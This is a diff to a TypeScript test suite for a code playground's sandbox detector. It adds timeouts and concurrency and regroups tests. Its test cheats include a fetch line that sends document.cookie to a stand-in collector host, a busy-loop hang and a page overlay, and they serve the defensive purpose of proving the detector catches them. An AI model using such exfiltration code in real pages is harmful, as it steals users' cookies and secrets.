@@ -68,17 +68,38 @@ after(async () => {
   collector.close();
 });
 
+const LOOK_MS = 20_000;
+const CHEATS_AT_ONCE = { concurrency: 6 };
+
+async function within<T>(step: string, work: Promise<T>): Promise<T> {
+  let timer: NodeJS.Timeout | undefined;
+  const stalled = new Promise<never>((_, reject) => {
+    timer = setTimeout(() => reject(new Error(`the detector stalled for ${LOOK_MS / 1000} s in ${step}`)), LOOK_MS);
+  });
+  try {
+    return await Promise.race([work, stalled]);
+  } finally {
+    clearTimeout(timer);
+  }
+}
+
 async function lookAt(code: string): Promise<Look & { problems: string[]; url: string; storage: unknown }> {
-  const page = await browser.newPage();
+  const page = await within("opening a page", browser.newPage());
   const problems: string[] = [];
   page.on("pageerror", (e) => problems.push(e.message));
   try {
-    await page.goto(`${origin}/`);
-    const result = await page.evaluate((c) => (window as unknown as { __look: (c: string) => Promise<Look> }).__look(c), code);
-    const storage = await page.evaluate(() => ({ cookie: document.cookie, storage: localStorage.getItem("secret"), global: (window as unknown as { SECRET?: string }).SECRET ?? null, dom: document.getElementById("secret")!.textContent }));
+    await within("loading the page", page.goto(`${origin}/`, { timeout: LOOK_MS }));
+    const result = await within(
+      "look()",
+      page.evaluate((c) => (window as unknown as { __look: (c: string) => Promise<Look> }).__look(c), code),
+    );
+    const storage = await within(
+      "reading the secrets back",
+      page.evaluate(() => ({ cookie: document.cookie, storage: localStorage.getItem("secret"), global: (window as unknown as { SECRET?: string }).SECRET ?? null, dom: document.getElementById("secret")!.textContent })),
+    );
     return { ...result, problems, url: page.url(), storage };
   } finally {
-    await page.close();
+    await within("closing the page", page.close());
   }
 }
 
@@ -105,7 +126,7 @@ const CHEATS: Record<string, string> = {
   "hang": `setTimeout(() => { const t = Date.now(); while (Date.now() - t < 3500) {} }, 50);`,
 };
 
-describe("the playground's detector sees each cheat", () => {
+describe("the playground's detector sees each cheat", CHEATS_AT_ONCE, () => {
   test("every goal has a cheat", () => {
     assert.deepEqual(Object.keys(CHEATS).sort(), GOALS.map((g) => g.id).sort());
   });
@@ -136,7 +157,7 @@ const TOP_LEVEL_CHEATS: Record<string, string> = {
   "hang": `{ const t = Date.now(); while (Date.now() - t < 3500) {} }`,
 };
 
-describe("the detector sees each cheat when it runs as the module loads", () => {
+describe("the detector sees each cheat when it runs as the module loads", CHEATS_AT_ONCE, () => {
   for (const g of GOALS) {
     test(g.id, async () => {
       const r = await lookAt(topLevel(TOP_LEVEL_CHEATS[g.id].replace("COLLECTOR", collectorOrigin)));
@@ -146,49 +167,51 @@ describe("the detector sees each cheat when it runs as the module loads", () => 
   }
 });
 
-test("a secret the program surfaces is reported without the secret itself", async () => {
-  const r = await lookAt(raw(show(`"global " + window.SECRET`)));
-  assert.deepEqual(r.reached, ["read-global"]);
-  assert.equal(r.evidence.boxText, "global [the global secret]");
-});
+describe("what the detector reports", CHEATS_AT_ONCE, () => {
+  test("a secret the program surfaces is reported without the secret itself", async () => {
+    const r = await lookAt(raw(show(`"global " + window.SECRET`)));
+    assert.deepEqual(r.reached, ["read-global"]);
+    assert.equal(r.evidence.boxText, "global [the global secret]");
+  });
 
-test("a secret sent in a request is seen and hidden", async () => {
-  const r = await lookAt(raw(`fetch("COLLECTOR/?c=" + encodeURIComponent(document.cookie), { mode: "no-cors" });`.replace("COLLECTOR", collectorOrigin)));
-  assert.deepEqual(r.reached.sort(), ["network-out", "read-cookie"]);
-  assert.deepEqual(r.evidence.collectorHits, [`${collectorOrigin}/?c=secret%3D[the cookie secret]`]);
-});
+  test("a secret sent in a request is seen and hidden", async () => {
+    const r = await lookAt(raw(`fetch("COLLECTOR/?c=" + encodeURIComponent(document.cookie), { mode: "no-cors" });`.replace("COLLECTOR", collectorOrigin)));
+    assert.deepEqual(r.reached.sort(), ["network-out", "read-cookie"]);
+    assert.deepEqual(r.evidence.collectorHits, [`${collectorOrigin}/?c=secret%3D[the cookie secret]`]);
+  });
 
-test("drawing over the page outside the box is seen", async () => {
-  const r = await lookAt(raw(`setTimeout(() => { const d = document.createElement("div"); d.style.cssText = "position:fixed;inset:0;background:red"; document.getElementById("box").appendChild(d); }, 200);`));
-  assert.ok(r.evidence.drewOutside);
-  assert.ok(r.reached.includes("write-outside"));
-});
+  test("drawing over the page outside the box is seen", async () => {
+    const r = await lookAt(raw(`setTimeout(() => { const d = document.createElement("div"); d.style.cssText = "position:fixed;inset:0;background:red"; document.getElementById("box").appendChild(d); }, 200);`));
+    assert.ok(r.evidence.drewOutside);
+    assert.ok(r.reached.includes("write-outside"));
+  });
 
-test("a compiled program that uses its box and the pointer reaches nothing, and the secrets are taken away after", async () => {
-  const compiled = compile(
-    {
-      "main.thx": `import { useState, useFrame, usePointer, useKeys, css } from "thixo";
-import { say } from "bench";
-export default function App() {
-  const [t, setT] = useState(0);
-  const p = usePointer();
-  const keys = useKeys();
-  useFrame((time) => setT(time));
-  return <svg width="400" height="300" className={css({ display: "block" })} onClick={() => say("hi " + Math.round(p.x) + "," + Math.round(p.y))}>
-    <circle cx={200 + Math.cos(t) * 80} cy={150} r={20} fill="teal" />
-    <text x="10" y="20">{"inside " + p.inside + " keys " + keys.length}</text>
-  </svg>;
-}
-`,
-    },
-    { modules: { bench: { dts: BENCH_DTS } } },
-  );
-  assert.ok(compiled.ok, JSON.stringify(!compiled.ok && compiled.errors));
-  const r = await lookAt(compiled.code);
-  assert.deepEqual(r.reached, [], JSON.stringify(r.evidence));
-  assert.deepEqual(r.evidence.said, ["hi 200,150"], "the click landed in the middle of the box");
-  assert.match(r.evidence.boxText, /inside true/);
-  assert.deepEqual(r.evidence.runtimeErrors, []);
-  assert.deepEqual(r.problems, []);
-  assert.deepEqual(r.storage, { cookie: "", storage: null, global: null, dom: "" });
+  test("a compiled program that uses its box and the pointer reaches nothing, and the secrets are taken away after", async () => {
+    const compiled = compile(
+      {
+        "main.thx": `import { useState, useFrame, usePointer, useKeys, css } from "thixo";
+  import { say } from "bench";
+  export default function App() {
+    const [t, setT] = useState(0);
+    const p = usePointer();
+    const keys = useKeys();
+    useFrame((time) => setT(time));
+    return <svg width="400" height="300" className={css({ display: "block" })} onClick={() => say("hi " + Math.round(p.x) + "," + Math.round(p.y))}>
+      <circle cx={200 + Math.cos(t) * 80} cy={150} r={20} fill="teal" />
+      <text x="10" y="20">{"inside " + p.inside + " keys " + keys.length}</text>
+    </svg>;
+  }
+  `,
+      },
+      { modules: { bench: { dts: BENCH_DTS } } },
+    );
+    assert.ok(compiled.ok, JSON.stringify(!compiled.ok && compiled.errors));
+    const r = await lookAt(compiled.code);
+    assert.deepEqual(r.reached, [], JSON.stringify(r.evidence));
+    assert.deepEqual(r.evidence.said, ["hi 200,150"], "the click landed in the middle of the box");
+    assert.match(r.evidence.boxText, /inside true/);
+    assert.deepEqual(r.evidence.runtimeErrors, []);
+    assert.deepEqual(r.problems, []);
+    assert.deepEqual(r.storage, { cookie: "", storage: null, global: null, dom: "" });
+  });
 });
